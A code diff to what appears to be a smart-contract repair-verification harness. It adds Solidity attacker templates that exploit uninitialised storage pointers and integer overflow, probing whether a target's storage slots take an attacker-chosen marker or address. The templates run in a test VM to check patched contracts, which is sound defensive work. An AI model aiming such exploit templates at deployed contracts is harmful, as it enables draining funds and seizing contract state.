@@ -2366,6 +2366,78 @@ contract Attacker {
 }
 """
 
+STORAGE_ALIAS_ATTACKER = _ATTACKER_HEADER + """
+contract Attacker {
+    /// A value the attacker chose, sitting in a word nothing in the contract assigned.
+    ///
+    /// An uninitialised local points at slot 0, so its fields land in the first state
+    /// variables. Many functions write those legitimately -- `lastPlayed = now` -- so a
+    /// low word changing proves nothing. What proves it is the word taking the
+    /// attacker's own value, the marker it passed or its own address: on `name_registrar`
+    /// that value is the `unlocked` flag, and the call the flag was guarding succeeds.
+    /// The low byte is set so that a marker landing in a `bool` reads true.
+    uint256 internal constant MARK = 0x5011d5317ca11ed0000000000000000000000000000000000000000000000001;
+
+    function attack(address t, uint256[] memory hint) external payable returns (bool) {
+        if (_tryAs(t, address(0))) return true;
+        for (uint256 i = 0; i < hint.length; ++i) {
+            address who = address(uint160(hint[i]));
+            if (_isUsableActor(who) && _tryAs(t, who)) return true;
+        }
+        return false;
+    }
+
+    function _tryAs(address t, address who) internal returns (bool) {
+        bytes[2] memory calls = [__DRAIN_CALL_MARKED__, __DRAIN_CALL_SMALL__];
+        for (uint256 c = 0; c < calls.length; ++c) {
+            for (uint256 m = 0; m < 2; ++m) {
+                if (_overwrites(t, who, calls[c], m == 0 ? 0 : __DRAIN_VALUE__)) return true;
+            }
+        }
+        return false;
+    }
+
+    /// In a frame that always reverts, so an attempt that fails leaves nothing behind.
+    function _overwrites(address t, address who, bytes memory payload, uint256 value)
+        internal returns (bool)
+    {
+        (, bytes memory ret) = address(this).call(abi.encodeWithSelector(
+            this.probeOverwrite.selector, t, who, payload, value));
+        return ret.length == 32 && abi.decode(ret, (bool));
+    }
+
+    function probeOverwrite(address t, address who, bytes memory payload, uint256 value)
+        external
+    {
+        require(msg.sender == address(this));
+        uint256[8] memory pre;
+        for (uint256 i = 0; i < 8; ++i) pre[i] = _word(t, i);
+        if (who != address(0)) {
+            _vmAddr().call(abi.encodeWithSignature("deal(address,uint256)", who, value + 1 ether));
+            _actAs(who);
+        }
+        (bool ok, ) = t.call{value: value}(payload);
+        _stopActing();
+        bool found = false;
+        uint256 me = uint160(who == address(0) ? address(this) : who);
+        for (uint256 i = 0; ok && i < 8; ++i) {
+            uint256 post = _word(t, i);
+            if (post != pre[i] && (post == MARK || post == me)) found = true;
+        }
+        bytes memory out = abi.encode(found);
+        assembly { revert(add(out, 32), mload(out)) }
+    }
+
+    function _word(address t, uint256 slot) internal returns (uint256) {
+        (, bytes memory ret) = _vmAddr().call(abi.encodeWithSignature(
+            "load(address,bytes32)", t, bytes32(slot)));
+        return abi.decode(ret, (uint256));
+    }
+
+    receive() external payable {}
+}
+"""
+
 TIMESTAMP_ATTACKER = _ATTACKER_HEADER + """
 contract Attacker {
     /// Timestamp dependence pays out when a block-time condition happens to hold, so
@@ -2461,7 +2533,39 @@ contract Attacker {
     /// check passes; the actor had only ever sent ether-sized amounts, so one of the most
     /// expensive overflows on record was reported undecided.
     function _wrapsPastItsBound(address t) internal returns (bool) {
-        return !_serves(t, __DRAIN_CALL_LARGE__) && _serves(t, __DRAIN_CALL_HUGE__);
+        if (!_serves(t, __DRAIN_CALL_LARGE__) && _serves(t, __DRAIN_CALL_HUGE__)) return true;
+        return _fallsAsItGrows(t);
+    }
+
+    /// A bigger input leaving a smaller result, which the same reasoning rules out for
+    /// anything that did not wrap. `count *= input` takes 2 to 2^129 and then to 0.
+    function _fallsAsItGrows(address t) internal returns (bool) {
+        (bool ok, uint256[8] memory large) = _wordsAfter(t, __DRAIN_CALL_LARGE__);
+        if (!ok) return false;
+        (bool served, uint256[8] memory huge) = _wordsAfter(t, __DRAIN_CALL_HUGE__);
+        if (!served) return false;
+        for (uint256 i = 0; i < 8; ++i) {
+            if (large[i] > uint256(vm_load(t, i)) && huge[i] < large[i]) return true;
+        }
+        return false;
+    }
+
+    function _wordsAfter(address t, bytes memory payload)
+        internal returns (bool ok, uint256[8] memory words)
+    {
+        (, bytes memory ret) = address(this).call(
+            abi.encodeWithSelector(this.probeWords.selector, t, payload));
+        if (ret.length != 288) return (false, words);
+        (ok, words) = abi.decode(ret, (bool, uint256[8]));
+    }
+
+    function probeWords(address t, bytes memory payload) external {
+        require(msg.sender == address(this));
+        (bool ok, ) = t.call(payload);
+        uint256[8] memory words;
+        for (uint256 i = 0; i < 8; ++i) words[i] = uint256(vm_load(t, i));
+        bytes memory out = abi.encode(ok, words);
+        assembly { revert(add(out, 32), mload(out)) }
     }
 
     function _serves(address t, bytes memory payload) internal returns (bool) {
@@ -2578,6 +2682,7 @@ ATTACKER_BY_PATTERN: dict[str, tuple[str, ...]] = {
     "vuln.replace_weak_randomness": (WEAK_RANDOMNESS_ATTACKER, TIMESTAMP_ATTACKER),
     "vuln.blockhash_window":        (STALE_BLOCKHASH_ATTACKER,),
     "vuln.pull_over_push":          (BLOCKING_PAYEE_ATTACKER,),
+    "vuln.memory_for_local":        (STORAGE_ALIAS_ATTACKER,),
 }
 
 # Which repair decides the actor when a round plans several.
@@ -2598,6 +2703,7 @@ ACTOR_PRIORITY: tuple[str, ...] = (
     "vuln.replace_weak_randomness",
     "vuln.blockhash_window",
     "vuln.pull_over_push",
+    "vuln.memory_for_local",
     "vuln.check_return_value",
     "vuln.explicit_overflow_check",
 )
@@ -2615,6 +2721,7 @@ ATTACKER_BY_DETECTOR: dict[str, str] = {
     "unchecked-lowlevel": UNCHECKED_CALL_ATTACKER,
     "unchecked-send": UNCHECKED_CALL_ATTACKER,
     "unchecked-transfer": UNCHECKED_CALL_ATTACKER,
+    "uninitialized-storage": STORAGE_ALIAS_ATTACKER,
     "weak-prng": WEAK_RANDOMNESS_ATTACKER,
     "timestamp": TIMESTAMP_ATTACKER,
     "block-other-parameters": TIMESTAMP_ATTACKER,
@@ -2632,7 +2739,8 @@ def select_attacker(findings: list[dict] | None,
                     pattern_ids: list[str] | None = None,
                     acc_sig: str = "", _preselected: str = "", drain_value: str = "0",
                     literal_callees: tuple[str, ...] = (),
-                    drain_large: str = "", drain_huge: str = "") -> str:
+                    drain_large: str = "", drain_huge: str = "",
+                    drain_marked: str = "", drain_small: str = "") -> str:
     """Choose the adversarial actor, bound to this contract's actual entrypoints.
 
     The signatures used to be literal `deposit()` / `withdraw()`. That works on a fixture
@@ -2674,6 +2782,8 @@ def select_attacker(findings: list[dict] | None,
     return (src.replace("__FUND_CALL__", fund_call)
                .replace("__DRAIN_CALL_LARGE__", drain_large or drain_call)
                .replace("__DRAIN_CALL_HUGE__", drain_huge or drain_call)
+               .replace("__DRAIN_CALL_MARKED__", drain_marked or drain_call)
+               .replace("__DRAIN_CALL_SMALL__", drain_small or drain_call)
                .replace("__DRAIN_CALL__", drain_call)
                .replace("__FUND_SIG__", fund_sig)
                .replace("__DRAIN_SIG__", drain_sig)
@@ -3068,6 +3178,11 @@ def synthesise(out_dir: Path | str, contract: str, mode: EquivalenceMode,
                                      ).replace("_addrs()", "_pair()"),
         drain_huge=attacker_payload(drain_ep, "withdraw()", "(uint256(1) << 255)"
                                     ).replace("_addrs()", "_pair()"),
+        # Every word the actor chooses is the marker, so whichever one lands is seen. And
+        # a small amount, for `require(number <= 10)`, with the address as its evidence.
+        drain_marked=attacker_payload(drain_ep, "withdraw()", "MARK"
+                                      ).replace("bytes32(0)", "bytes32(MARK)"),
+        drain_small=attacker_payload(drain_ep, "withdraw()", "1"),
         guess_sig=(g.sig if (g := discover_guess(eps)) else "guess(uint256)"),
         lock_sig=(k.sig if (k := discover_lock(eps)) else "lockInGuess(bytes32)"),
         acc_sig=(a.sig if (a := discover_accumulator(eps)) else ""),
